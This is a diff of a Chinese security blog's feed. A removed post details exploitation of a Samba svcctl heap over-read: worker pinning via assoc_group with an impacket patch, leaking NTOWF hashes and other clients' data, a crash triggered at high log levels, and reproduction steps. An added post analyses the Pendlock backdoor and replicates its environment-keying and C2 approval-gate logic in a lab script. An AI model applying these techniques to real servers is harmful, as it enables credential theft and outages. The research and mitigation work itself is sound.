-<td style="text-align:right">0 / 1 / 35</td>
-<td>0x7a WERR_INSUFFICIENT_BUFFER</td>
-<td style="text-align:right">0</td>
-</tr>
-<tr>
-<td style="text-align:right">36</td>
-<td style="text-align:right">36</td>
-<td>0</td>
-<td style="text-align:right">0</td>
-</tr>
-<tr>
-<td style="text-align:right">37</td>
-<td style="text-align:right">37</td>
-<td>0</td>
-<td style="text-align:right">0</td>
-</tr>
-<tr>
-<td style="text-align:right">40</td>
-<td style="text-align:right">40</td>
-<td>0</td>
-<td style="text-align:right">1</td>
-</tr>
-<tr>
-<td style="text-align:right">44</td>
-<td style="text-align:right">44</td>
-<td>0</td>
-<td style="text-align:right">2</td>
-</tr>
-<tr>
-<td style="text-align:right">48</td>
-<td style="text-align:right">48</td>
-<td>0</td>
-<td style="text-align:right">4</td>
-</tr>
-<tr>
-<td style="text-align:right">64</td>
-<td style="text-align:right">64</td>
-<td>0</td>
-<td style="text-align:right">10</td>
-</tr>
-<tr>
-<td style="text-align:right">128</td>
-<td style="text-align:right">128</td>
-<td>0</td>
-<td style="text-align:right">15</td>
-</tr>
-<tr>
-<td style="text-align:right">256</td>
-<td style="text-align:right">256</td>
-<td>0</td>
-<td style="text-align:right">38</td>
-</tr>
-<tr>
-<td style="text-align:right">512</td>
-<td style="text-align:right">512</td>
-<td>0</td>
-<td style="text-align:right">258</td>
-</tr>
-<tr>
-<td style="text-align:right">1024</td>
-<td style="text-align:right">1024</td>
-<td>0</td>
-<td style="text-align:right">737</td>
-</tr>
-<tr>
-<td style="text-align:right">2048</td>
-<td style="text-align:right">2048</td>
-<td>0</td>
-<td style="text-align:right">343</td>
-</tr>
-<tr>
-<td style="text-align:right">4096</td>
-<td style="text-align:right">4096</td>
-<td>0</td>
-<td style="text-align:right">597</td>
-</tr>
-<tr>
-<td style="text-align:right">8192</td>
-<td style="text-align:right">8192</td>
-<td>0</td>
-<td style="text-align:right">599</td>
-</tr>
-<tr>
-<td style="text-align:right">8193</td>
-<td style="text-align:right">—</td>
-<td>rpc_x_bad_stub_data</td>
-<td style="text-align:right">—</td>
-</tr>
-<tr>
-<td style="text-align:right">9000</td>
-<td style="text-align:right">—</td>
-<td>rpc_x_bad_stub_data</td>
-<td style="text-align:right">—</td>
-</tr>
-</tbody>
-</table>
-<p>（非零字节数每次采样会浮动，量级和趋势是稳的；比如 u1 第一次跑三连是 5095 / 5090 / 5090，上表是另一轮的近距离采样。）</p>
-<p>这张表有仨能直接拿去用的结论：</p>
-<ul>
-<li>上限是 8192。IDL 里的  <code>[range(0,8192)]</code>  范围检查拦下了 8193，想多要也没有。</li>
-<li>第一个泄露字节固定出现在 reply offset 39，不是 36：36 字节结构后面还隔着 3 个字节（talloc 的对齐尾巴），再往后才是下一块 chunk 的元数据。</li>
-<li>offered=37 的尾部永远是 0。这条可以直接坑人：只探 &quot;36+1&quot; 字节的检测脚本，在漏洞版上读到的回包跟修复版长一个样，会给你一个 &quot;已修复&quot; 的假阴性结论。要确认至少把 offered 打到 40，想看清堆内容就 8192。</li>
-</ul>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976760225-mmuia-blog_4hao_fig2_offered_bound.png?v=2" alt="offered 边界实测条形图" /></p>
-<h2 id="5-个-rpcd_classic-worker把泄露钉到指定进程"><a class="anchor" href="#5-个-rpcd_classic-worker把泄露钉到指定进程">#</a> 5 个 rpcd_classic worker：把泄露钉到指定进程</h2>
-<p>svcctl 的 RPC 不是 smbd 自己答的，samba-dcerpcd 会把管道转给一个叫 rpcd_classic 的远端 worker。这个 worker 是 root 跑的，而且默认不止一个：我这边（worker-group=1）起的是 5 个，worker-index 0~4。</p>
-<p>有意思的是 SERVICE_STATUS_PROCESS 里本来就有  <code>process_id</code>  字段（offset 28），handler 里是  <code>svc_stat_proc.process_id = getpid()</code>  填的。每一条回包都自带 worker 的 PID，不用猜：</p>
-<table>
-<thead>
-<tr>
-<th>连接</th>
-<th>assoc_group</th>
-<th style="text-align:right">泄露里的 pid</th>
-<th style="text-align:right">worker-index</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>conn0</td>
-<td>0xa610</td>
-<td style="text-align:right">739535</td>
-<td style="text-align:right">0</td>
-</tr>
-<tr>
-<td>conn1</td>
-<td>0x14d3b</td>
-<td style="text-align:right">739621</td>
-<td style="text-align:right">1</td>
-</tr>
-<tr>
-<td>conn2</td>
-<td>0x27014</td>
-<td style="text-align:right">739624</td>
-<td style="text-align:right">2</td>
-</tr>
-<tr>
-<td>conn3</td>
-<td>0x3da01</td>
-<td style="text-align:right">739627</td>
-<td style="text-align:right">3</td>
-</tr>
-<tr>
-<td>conn4</td>
-<td>0x48901</td>
-<td style="text-align:right">739630</td>
-<td style="text-align:right">4</td>
-</tr>
-<tr>
-<td>conn5</td>
-<td>0xc429</td>
-<td style="text-align:right">739535</td>
-<td style="text-align:right">0</td>
-</tr>
-</tbody>
-</table>
-<p>6 条连接落在 5 个 worker 上，第 6 条绕回了 worker0。DCE/RPC 的 bind 里带一个  <code>assoc_group</code> ，同一个 association group 的 bind 会被 dcerpcd 派给同一个 worker。所以把别人正在用的 assoc_group 写进自己的 bind，你俩就落在同一个进程的堆上。我实测了一把：conn1 的 group 是 0xff94，新开一条 bind 强行也用 0xff94，拿到的 pid=743839，跟 conn1 一模一样。</p>
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 让 bind 带上指定的 assoc_group（impacket 默认填 0，填 0 就等 dcerpcd 随便分）</span></span><br><span class="line"><span class="keyword">import</span> impacket.dcerpc.v5.rpcrt <span class="keyword">as</span> rpcrt</span><br><span class="line"></span><br><span class="line">_OrigBind = rpcrt.MSRPCBind</span><br><span class="line"></span><br><span class="line"><span class="class"><span class="keyword">class</span> <span class="title">_Bind</span>(<span class="params">_OrigBind</span>):</span></span><br><span class="line">    <span class="function"><span class="keyword">def</span> <span class="title">__init__</span>(<span class="params">self, data=None, alignment=<span class="number">0</span></span>):</span></span><br><span class="line">        super().__init__(data, alignment)</span><br><span class="line">        <span class="keyword">if</span> data <span class="keyword">is</span> <span class="literal">None</span> <span class="keyword">and</span> FORCE_GROUP:      <span class="comment"># 想钉的 assoc_group</span></span><br><span class="line">            self[<span class="string">&quot;assoc_group&quot;</span>] = FORCE_GROUP</span><br><span class="line"></span><br><span class="line">rpcrt.MSRPCBind = _Bind</span><br></pre></td></tr></table></figure>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976765525-ec613-blog_4hao_fig3_workers_marke.png?v=2" alt="5 个 rpcd_classic worker 与 assoc_group 钉选" /></p>
-<h2 id="三条公开分析里没写的新发现"><a class="anchor" href="#三条公开分析里没写的新发现">#</a> 三条公开分析里没写的新发现</h2>
-<h3 id="一-跨客户端种字泄露窗口就是被复用的-talloc-片"><a class="anchor" href="#一-跨客户端种字泄露窗口就是被复用的-talloc-片">#</a> 一、跨客户端 &quot;种字&quot;：泄露窗口就是被复用的 talloc 片</h3>
-<p>advisory 里只用一句 &quot;包含其他客户端的会话数据&quot; 带过，读起来像是碰运气。我做了个受控实验：客户端 A 是匿名连接（泄露者），客户端 B 钉到同一个 worker 上，只干一件事 —— 拿一个长名字去  <code>OpenServiceW</code> （ <code>MARKER_LEAK_9f3c2a</code> ，服务当然不存在，返回 ERROR_SERVICE_DOES_NOT_EXIST）。然后 A 连打 12 条泄露：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">iter 0   nz 1933   utf16 132</span><br><span class="line">iter 1   nz 1930   utf16 132</span><br><span class="line">iter 2   nz 1950   utf16 132</span><br><span class="line">...</span><br><span class="line">iter 11  nz 1219   utf16 132</span><br></pre></td></tr></table></figure>
-<p>12 次里有 12 次，B 的服务名都躺在 A 的回包 offset 132 上（UTF-16LE）。换一轮、换 worker 位置会漂（见过一次是从第 4 次泄露起出现在 4770，还是 ASCII 形态），说明这块窗口是  <code>p-&gt;mem_ctx</code>  这个 talloc pool 被上一个请求复用后的残片，而不是随机地址。这也解释了下面那件事为什么会翻车。</p>
-<p>顺带一提，这一个 8192 字节回包里数到 107 个 8 字节对齐的指针：0x55/0x56/0x57 开头的指向堆，0x7f 开头的指向 libndr 那些库，ASLR 一圈都不用绕；还有整段  <code>/etc/passwd</code>  文本，因为 getpwnam 的缓冲也在这堆里。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976770314-3s01g-blog_4hao_fig4_leak_contents.png?v=2" alt="一个 8192 字节回包里能读到什么" /></p>
-<h3 id="二-条件性负样本只钉一个-assoc_group-的-75-条-0-命中"><a class="anchor" href="#二-条件性负样本只钉一个-assoc_group-的-75-条-0-命中">#</a> 二、条件性负样本：只钉一个 assoc_group 的 75 条 0 命中</h3>
-<p>公开 PoC 里最 dirty 的一招是 &quot;先拿错误口令对目标账号做一次 NTLM RPC bind（口令错不要紧，认证路径会把账号的 NTOWF 读进 worker 的堆），然后对泄露结果做 diff&quot;。我照这个思路试了一遍：先算出 u1 的 NTOWF（取前 4 字节  <code>0xdc901b4d</code>  做精确比对，其余略），钉在同一个 assoc_group 上做了 25 次错误口令的 NTLM bind，每次之后打 3 条泄露 ——75 条里一次都没捞到那 16 字节。</p>
-<p>但这是个条件性负样本，不能读成 &quot;链不成立&quot;：25 次 prime 和紧随的 3 条泄露全在同一个 assoc_group 里，等于只盯着一个 rpcd_classic worker 的堆，采样窗口就只有那么几条连接。后续把采样扩成跨 worker 的轮询就复现了：3 条连接分别被 assoc_group 钉到 3 个不同的 rpcd_classic worker，对它们轮询，第 0~3 轮就拿到了 NTOWF，三次偏移分别是 2099、5651、7299。</p>
-<p>所以 &quot;错口令 NTLM bind → NTOWF 进 worker 堆 → 同 worker 的 svcctl over-read 把它读出来&quot; 这条链在 4.22.11 上是成立的。在 Debian 13 上跟着测的朋友如果 0 命中，先确认你的泄露连接有没有和 prime 落进同一个 worker，别把采样假阴性写成 &quot;已修复&quot;。</p>
-<p>顺手把另外两条路也堵死了，一并记下来：</p>
-<ul>
-<li><code>info_level</code>  传 1 / 2 / 0xffffffff：服务端返回  <code>WERR_INVALID_LEVEL</code> （0x7c），8192 字节回包全是零 ——stub 那边本来就是 talloc_zero 出来的，没有第二条变体。</li>
-<li>想捞别人的 session_key：试了客户端 u2 走 NTLM bind 之后搜它的 16 字节 session key（ <code>57676b76536b453873345353306d7377</code> ），30 条泄露 0 命中；而且挂上 u2 之后第一条泄露的非零字节从 4000+ 掉到 37，认证路径会重置这块 pool，想捞得挑别的时间窗。</li>
-</ul>
-<h3 id="三-高-debug-level-下一个包把-worker-打死sigsegv-in-ndr_print_array_uint8"><a class="anchor" href="#三-高-debug-level-下一个包把-worker-打死sigsegv-in-ndr_print_array_uint8">#</a> 三、高 debug level 下，一个包把 worker 打死（SIGSEGV in ndr_print_array_uint8）</h3>
-<p>这条是意外。我把  <code>smb.conf</code>  的 log level 开到 10 排查别的东西，接着打了十几次 8192 的请求，然后 rpcd_classic 挂了一个：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">rpcd_classic[739535]: INTERNAL ERROR: Signal 11: Segmentation fault in rpcd_classic pid 739535 (4.22.11-Debian-4.22.11+dfsg-0+deb13u1)</span><br><span class="line">BACKTRACE: 24 stack frames</span><br><span class="line">  #4 libndr.so.6(ndr_print_array_uint8+0xb2)</span><br><span class="line">  #5 libndr-standard.so.0(ndr_print_svcctl_QueryServiceStatusEx+0x12d)</span><br><span class="line">  #6 libndr.so.6(ndr_print_function_debug+0x68)</span><br><span class="line">  #7 rpcd_classic(svcctl__op_reply+0x2e10)</span><br></pre></td></tr></table></figure>
-<p>原因是服务端 stub 在序列化回包前，会按 debug 级别用  <code>ndr_print_*</code>  把整个 out 结构打一遍；它照  <code>needed</code> （8192）去走那个 36 字节的 blob，走到底踩进没映射的页。我回头用 log level 0/1/2/3 各打了 5 发 8192 的泄露，都没崩 —— 所以这是 &quot;开了高 debug 的机器&quot; 才有的额外暴击，而且一次 SIGSEGV 会把同一个 worker 上所有客户端的连接一起带走。对外服务的 samba 别长期挂着 log level 10 排障就对了。</p>
-<h2 id="怎么修-怎么查"><a class="anchor" href="#怎么修-怎么查">#</a> 怎么修、怎么查</h2>
-<p>修复版本：Samba 4.25.4 / 4.24.11 / 4.23.15，Debian 已经回移到 4.22.11+dfsg-0+deb13u3（我们实测该版本全矩阵 0 泄露）。补丁做的事情： <code>buffer_size = blob.length</code> ，补  <code>blob.length &gt; r-&gt;in.offered</code>  的边界检查，再把 blob  <code>memcpy</code>  进 stub 分配好的 8192 字节缓冲里，顺带把  <code>svc_stat_proc = &#123;&#125;</code>  的初始化也补了。</p>
-<div class="note warning">
-<p><strong>缓解与自查</strong></p>
-<ul>
-<li>不能立刻升级的话， <code>restrict anonymous = 2</code>  能断掉匿名这条路（匿名打印 / 匿名共享会一起受影响），advisory 也是这么建议的。</li>
-<li>自查别只发 offered=36 的请求，那玩意儿在漏洞版上也返回全零；至少看到 offered=40 出现非零才算数。比较稳的办法是打 8192 看尾部非零字节。</li>
-<li>默认 log level 下这几条匿名 svcctl 请求不留什么痕迹（我们 log level 0~3 全程无感），要审计得自己上 full_audit 或者抓 IPC$ 的匿名会话。</li>
-</ul>
-</div>
-<div class="note info">
-<p><strong>复现清单</strong></p>
-<ol>
-<li>一台 Debian 13 VM，装 samba 4.22.11+dfsg-0+deb13u1（先关掉系统 smbd/nmbd/winbind）。</li>
-<li><code>ip netns add sambalab</code>  把 smbd 关进 netns，只留  <code>interfaces = lo</code>  +  <code>bind interfaces only = yes</code> ，别碰真网卡。</li>
-<li>smb.conf 里  <code>security = user</code> 、 <code>map to guest = bad user</code> 、 <code>restrict anonymous = 0</code> 、 <code>load printers = no</code> 。</li>
-<li>起 smbd 前记得  <code>cd /tmp &amp;&amp; TMPDIR=/tmp</code> （见下面踩坑第一条）。</li>
-<li>impacket venv 里：匿名连  <code>\pipe\svcctl</code>  →  <code>hROpenSCManagerW(dwDesiredAccess=SC_MANAGER_CONNECT)</code>  →  <code>hROpenServiceW(&quot;Spooler&quot;, SERVICE_QUERY_STATUS)</code>  →  <code>RQueryServiceStatusEx(info_level=0, cbBufSize=8192)</code> ，然后直接拆 4 字节 NDR 长度 + 缓冲。</li>
-</ol>
-</div>
-<h2 id="踩过的三个坑"><a class="anchor" href="#踩过的三个坑">#</a> 踩过的三个坑</h2>
-<p><strong>坑一：匿名开 IPC$ 一直是 STATUS_ACCESS_DENIED。</strong> 日志里  <code>Successful AuthZ: [SMB2,NTLMSSP] user [NT AUTHORITY]\[ANONYMOUS LOGON] [S-1-5-7]</code>  之后照样被拒（0xc0000022）。翻了 samba 的  <code>loadparm.c</code>  才知道  <code>lp_add_ipc()</code>  把 IPC$ 这个 share 的 path 设成了  <code>tmpdir()</code> ；而我 shell 里的 TMPDIR 指向一个 nobody (65534) 进不去的目录， <code>vfs_ChDir</code>  失败就把整个连接拒了。启动 smbd 前  <code>cd /tmp &amp;&amp; TMPDIR=/tmp</code> ，问题消失。</p>
-<p><strong>坑二： <code>/usr/libexec/samba/samba-dcerpcd</code>  和 smbd 里编译死的  <code>/usr/lib/x86_64-linux-gnu/samba</code>  对不上。</strong> dcerpcd 起不来的时候，所有管道访问还是 access denied，看着像权限问题，其实是找不到 helper。我手工做了几个软链接才把 dcerpcd 和 5 个 rpcd_classic 拉起来。</p>
-<p><strong>坑三：impacket 的  <code>dce.bind()</code>  在口令错误时不抛异常。</strong> 它发完最后一轮 NTLM 报文就 return，服务端的 bind_nak 根本没读，屏幕上会打印 &quot;BIND SUCCEEDED (unexpected!)&quot;—— 其实认证早就失败了，别被它骗。</p>
-<p>参考：Samba 安全公告 CVE-2026-125632、Samba bug #16247、Debian 安全跟踪页（samba 4.22.11+dfsg-0+deb13u3 changelog）、公开 PoC 仓库 Dannners/CVE-2026-125632_POC。</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>Samba</tag>
-        <tag>CVE-2026-125632</tag>
-        <tag>堆越界读</tag>
-        <tag>DCE/RPC</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>CVE-2026-125632 补完：NTOWF 定向回捞、worker 编号指纹与 300 次 8 KiB 采样</title>
     <url>/2026/12/22/samba-svcctl-cve-2026-125632-ntowf-priming/</url>
     <content><![CDATA[<h2 id="cve-2026-125632-补完ntowf-定向回捞-worker-编号指纹与-300-次-8-kib-采样"><a class="anchor" href="#cve-2026-125632-补完ntowf-定向回捞-worker-编号指纹与-300-次-8-kib-采样">#</a> CVE-2026-125632 补完：NTOWF 定向回捞、worker 编号指纹与 300 次 8 KiB 采样</h2>
@@ -3017,8 +2498,8 @@
         <category>安全研究</category>
       </categories>
       <tags>
-        <tag>漏洞复现</tag>
         <tag>漏洞分析</tag>
+        <tag>漏洞复现</tag>
         <tag>Samba</tag>
         <tag>CVE-2026-126983</tag>
       </tags>
@@ -3148,8 +2629,8 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>Linux内核</tag>
         <tag>漏洞分析</tag>
+        <tag>Linux内核</tag>
         <tag>CVE-2026-143204</tag>
         <tag>CVE-2026-143466</tag>
         <tag>Use-After-Rebirth</tag>
@@ -3770,6 +3251,34 @@
 ]]></content>
   </entry>
   <entry>
+    <title>电脑没有声音解决方案</title>
+    <url>/2020/10/10/%E7%94%B5%E8%84%91%E6%B2%A1%E6%9C%89%E5%A3%B0%E9%9F%B3%E8%A7%A3%E5%86%B3%E6%96%B9%E6%A1%88/</url>
+    <content><![CDATA[<p>电脑没有声音最常见的问题在于</p>
+<p><img data-src="https://ae01.alicdn.com/kf/Uec4256d264e34cc48b99124154f2442fF.jpg" alt="img" /></p>
+<p>1. 系统组件没有打开<br />
+ 2. 没有安装对应的驱动程序</p>
+<p>（win10)</p>
+<p>第一步，请右键右下角的声音图标，选择声音疑难解答，根据提示操作</p>
+<p>操作完成后，请打开您的杀毒软件，把启动项的声卡驱动给启用一下，并且重启</p>
+<p>若还没有声音....</p>
+<p>第二步</p>
+<p>建议打开驱动精灵，找到您的声卡驱动，点更新或者重新安装</p>
+<p>第三步</p>
+<p>打开您的声卡驱动选择输出的设备</p>
+<p>第四步</p>
+<p>右键此电脑 / 我的电脑，选择管理 - 打开设备管理 - 选择声音输入和输出，右键该驱动，选择回退驱动试试。</p>
+<p>若还是没有声音，建议您到您电脑官网下载对应驱动，并且排除外接设备或者硬件问题</p>
+<p>那如果是您插上了耳机有声音，但是其他的外接扬声器没有声音，应该是您声卡的配置错误或者该硬件问题，建议您拿此硬件到其他设备尝试。</p>
+<p>那如果重装了，您插上了耳机有声音，但是其他的外接扬声器没有声音，应该是您硬件问题，建议您拿此硬件到其他设备尝试。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>声音</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>电脑没网络解决方案</title>
     <url>/2020/10/10/%E7%94%B5%E8%84%91%E6%B2%A1%E7%BD%91%E7%BB%9C%E8%A7%A3%E5%86%B3%E6%96%B9%E6%A1%88/</url>
     <content><![CDATA[<p>电脑没网络？电脑没网络请提供以下回答！<br />
@@ -3809,34 +3318,6 @@
       </categories>
       <tags>
         <tag>网络</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>电脑没有声音解决方案</title>
-    <url>/2020/10/10/%E7%94%B5%E8%84%91%E6%B2%A1%E6%9C%89%E5%A3%B0%E9%9F%B3%E8%A7%A3%E5%86%B3%E6%96%B9%E6%A1%88/</url>
-    <content><![CDATA[<p>电脑没有声音最常见的问题在于</p>
-<p><img data-src="https://ae01.alicdn.com/kf/Uec4256d264e34cc48b99124154f2442fF.jpg" alt="img" /></p>
-<p>1. 系统组件没有打开<br />
- 2. 没有安装对应的驱动程序</p>
-<p>（win10)</p>
-<p>第一步，请右键右下角的声音图标，选择声音疑难解答，根据提示操作</p>
-<p>操作完成后，请打开您的杀毒软件，把启动项的声卡驱动给启用一下，并且重启</p>
-<p>若还没有声音....</p>
-<p>第二步</p>
-<p>建议打开驱动精灵，找到您的声卡驱动，点更新或者重新安装</p>
-<p>第三步</p>
-<p>打开您的声卡驱动选择输出的设备</p>
-<p>第四步</p>
-<p>右键此电脑 / 我的电脑，选择管理 - 打开设备管理 - 选择声音输入和输出，右键该驱动，选择回退驱动试试。</p>
-<p>若还是没有声音，建议您到您电脑官网下载对应驱动，并且排除外接设备或者硬件问题</p>
-<p>那如果是您插上了耳机有声音，但是其他的外接扬声器没有声音，应该是您声卡的配置错误或者该硬件问题，建议您拿此硬件到其他设备尝试。</p>
-<p>那如果重装了，您插上了耳机有声音，但是其他的外接扬声器没有声音，应该是您硬件问题，建议您拿此硬件到其他设备尝试。</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>声音</tag>
       </tags>
   </entry>
   <entry>
@@ -3930,6 +3411,525 @@
       </categories>
       <tags>
         <tag>线路</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>只对一台机器解锁：拆 Pendlock 的审批闸门与环境密钥</title>
+    <url>/2026/12/22/pendlock-approval-gate-env-keying/</url>
+    <content><![CDATA[<h2 id="一个被端侧拦了三次的投递链"><a class="anchor" href="#一个被端侧拦了三次的投递链">#</a> 一个被端侧拦了三次的投递链</h2>
+<p>Bitdefender 在 12 月公开了 Rust 后门 Pendlock 的分析：英国一家机构在 10 月 13 日 11:55 落地  <code>C:\Users\Public\kcinst32.dll</code> ，11:57 由服务拉起  <code>cmd.exe /c start C:\Users\Public\kcinst.exe</code> （SYSTEM 权限），12:21 换成第二版重试；9 天后 10 月 22 日 16:23 又换第三版，16:24 再次拉起。三次 loader 全被端侧拦下，植入体一次都没跑起来，但攻击者换版本的节奏没停。</p>
+<a id="more"></a>
+<p>这条链的每一段都能在公开报告里对上号：loader  <code>KcInst32.dll</code>  只有 18,944 字节，导出函数  <code>KcPostInstall</code>  是空的，活全在  <code>DllMain</code>  里；它读取同目录的  <code>unknown.ico</code> （154 KB 的 Donut shellcode，Chaskey-CTR 加密），解密出约 200 KB 的 Rust stager，映射进隐藏且挂起的  <code>msiexec.exe</code>  里执行。stager 自带静态链接的 mbedTLS 1.2，直接走 Winsock 发  <code>POST /api/v2/sdk/init</code> ，UA 写成  <code>WorkspaceCloud-SDK/4.2.1</code> ，C2 挂在 CloudFront 后面。植入体是 515 KB 的 Rust DLL，编译时间 2026-09-20 04:32 UTC，比 stager 晚 10 分钟，支持 40 条命令。</p>
+<p>入口怀疑是内网那台 AhsayCBS 备份服务器，对应 CVE-2026-105133 与 CVE-2026-105134，厂商热修发布于 10 月 12 日，正好在第一次投递前一天。报告也写明这只是时间窗口吻合，没有拿到实锤。</p>
+<p>真正让这套东西值得单独拆的，是它对付沙箱和哈希情报的方式：不靠免杀，靠「不给」。</p>
+<h2 id="四层关卡域-审批-主机名-重加密"><a class="anchor" href="#四层关卡域-审批-主机名-重加密">#</a> 四层关卡：域、审批、主机名、重加密</h2>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797969979371-z1q22-pendlock-layers.png?v=2" alt="Pendlock 四层过滤示意" /></p>
+<p><strong>第一层，loader 绑域。</strong> 第三版 loader 读取本机的 AD DNS 域名，做 SHA-256 后与内置哈希比对；不匹配就静默返回，宿主进程照常运行，不报错也不崩。匹配后用「域名 + 载荷头部盐」的 SHA-256 切出 AES-128-CBC 的 key 和 IV。域名本身不写在 loader 里，所以副本拿到别处根本解不开 —— 代价是攻击者动手前就得知道目标的内部域名。</p>
+<p><strong>第二层，C2 审批闸门。</strong> stager 把主机指纹（计算机名、AD 域、PID、宿主进程名，英国版还加了 MAC）用 AES-256-GCM 加密后塞进  <code>d</code>  字段， <code>fp</code>  其实是 build ID（AES key 的 SHA-256 前 16 位 hex）。C2 的回复只有四种： <code>pending</code> （≤256 字节，睡 14.6~25.4 秒再问，实现是  <code>14600 + rand() % 10801</code>  毫秒）、 <code>denied</code> （退出）、大于 256 字节（才是加密载荷）、其他（重试，连续三次失败后重新解析域名）。沙箱跑 stager 只能拿到 endless pending 或者 denied。</p>
+<p><strong>第三层，植入体绑单机。</strong> 配置块是 1024 字节，AES-128-ECB 加密，key 拆成  <code>CONFIG_KEY_PART_0</code> ~ <code>3</code>  四个 dword 放在  <code>.text</code>  段里，解密后开头是  <code>DE C0 AD DE BE EF CA FE</code> 。偏移  <code>0x23C</code>  是 keying 模式（0 关闭、1 计算机名、2 首块网卡 MAC 小写 12 位 hex、3 DNS 域）， <code>0x240</code>  存 32 字节 SHA-256 期望值。不匹配就  <code>ExitProcess(0)</code> ，在任何规避代码和网络代码之前。v2.5.3 相比 v2.5.2，1,243 个函数里 1,240 个完全一样，只多了两个新函数和改了一处启动调用 —— 加这把锁的成本极低。</p>
+<p><strong>第四层，每次下载重加密。</strong> Bitdefender 隔半小时从活 C2 取了两次载荷，两份文件除了加密配置块和解它的 key 之外完全一致。C2 每次现生成随机 key 重封装配置，所以同主机两次下载的哈希必然不同，哈希共享情报直接失效。</p>
+<div class="note warning">
+<p>第四层不是锁。key 跟着文件一起发，谁拿到文件都能解开配置 —— 它挡的是「同一个哈希传给下一个受害者」，不是「拿到副本的人运行它」。真正让副本失效的是第一层和第三层。</p>
+</div>
+<h2 id="本地复刻把四层压进一个脚本"><a class="anchor" href="#本地复刻把四层压进一个脚本">#</a> 本地复刻：把四层压进一个脚本</h2>
+<p>公开报告把协议和字段都给全了，我照着在 Linux 上写了个 160 行的实验脚本，不联网、不碰任何真实样本，只验证每一层的判定逻辑和量化表现。核心就是三段： <code>loader_build/loader_open</code>  做域锁， <code>seal_config/implant_run</code>  做主机名锁， <code>C2.poll</code>  做闸门和重加密。</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">loader_open</span>(<span class="params">blob: bytes, domain: str</span>) -&gt; bytes | <span class="keyword">None</span>:</span></span><br><span class="line">    salt, want, ct = blob[:<span class="number">16</span>], blob[<span class="number">16</span>:<span class="number">48</span>], blob[<span class="number">48</span>:]</span><br><span class="line">    <span class="keyword">if</span> sha256(domain.encode()) != want:      <span class="comment"># 不匹配就安静返回</span></span><br><span class="line">        <span class="keyword">return</span> <span class="literal">None</span></span><br><span class="line">    kh = sha256(domain.encode() + salt)</span><br><span class="line">    dec = Cipher(algorithms.AES(kh[:<span class="number">16</span>]), modes.CBC(kh[<span class="number">16</span>:<span class="number">32</span>])).decryptor()</span><br><span class="line">    pt = dec.update(ct) + dec.finalize()</span><br><span class="line">    <span class="keyword">return</span> pt[:-pt[<span class="number">-1</span>]]</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">implant_run</span>(<span class="params">pkg: dict</span>) -&gt; int:</span></span><br><span class="line">    key = bytes.fromhex(pkg[<span class="string">&quot;key&quot;</span>])</span><br><span class="line">    dec = Cipher(algorithms.AES(key), modes.ECB()).decryptor()</span><br><span class="line">    raw = dec.update(bytes.fromhex(pkg[<span class="string">&quot;cfg_ct&quot;</span>])) + dec.finalize()</span><br><span class="line">    cfg = json.loads(raw.rstrip(<span class="string">b&quot;\x00&quot;</span>))</span><br><span class="line">    mode = cfg[<span class="string">&quot;keying_mode&quot;</span>]                     <span class="comment"># 1=主机名 2=MAC 3=域</span></span><br><span class="line">    got = sha256(host_value(mode)).hex()</span><br><span class="line">    <span class="keyword">if</span> <span class="keyword">not</span> hmac.compare_digest(got, cfg[<span class="string">&quot;sealed&quot;</span>]):</span><br><span class="line">        <span class="keyword">return</span> <span class="number">3</span>                                  <span class="comment"># 对应 ExitProcess(0) 之前退出</span></span><br><span class="line">    <span class="keyword">return</span> <span class="number">0</span></span><br></pre></td></tr></table></figure>
+<p>闸门部分照着报告里的时序写： <code>pending</code>  时真的睡  <code>14.6 + rand(0,10.8)</code>  秒， <code>denied</code>  直接返回，批准后每次生成新的 32 字节 AES-GCM key 重封装。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py lock1</span><br><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py lock2</span><br><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py gate</span><br></pre></td></tr></table></figure>
+<p>跑出来的结果（本机实测，原样粘贴）：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[lock1] blob=640B  sha256=9b64e5081888119c</span><br><span class="line">[lock1] open in  corp.example.internal: OK</span><br><span class="line">[lock1] open in  lab.local: None (静默退出)</span><br><span class="line">[lock2] host=WS-0421 本机跑 -&gt; exit=0</span><br><span class="line">[lock2] 复制到 OTHER-PC -&gt; exit=3</span><br><span class="line">[lock2] mode2(MAC) exit=0  mode3(domain) exit=0</span><br><span class="line">[lock2] mode3 换域 wrong.local -&gt; exit=3</span><br><span class="line">[gate] sandbox init -&gt; &#123;&quot;status&quot;: &quot;pending&quot;&#125;</span><br><span class="line">[gate] sandbox poll #1 -&gt; b&#x27;&#123;&quot;status&quot;: &quot;pending&quot;&#125;&#x27; (23.5s)</span><br><span class="line">[gate] sandbox poll #2 -&gt; b&#x27;&#123;&quot;status&quot;: &quot;pending&quot;&#125;&#x27; (38.4s)</span><br><span class="line">[gate] approved payload1=2179B sha256=ccdbc5f9efa1a64a</span><br><span class="line">[gate] approved payload2=2179B sha256=d4ea203d278e9907</span><br><span class="line">[gate] same-hash? False</span><br><span class="line">[gate] payload1/payload2 内层配置相同? True  外层 key 不同? True</span><br><span class="line">[gate] payload1 本机跑 exit=0  payload2 本机跑 exit=0</span><br><span class="line">[gate] payload1 拷到 OTHER-PC exit=3</span><br></pre></td></tr></table></figure>
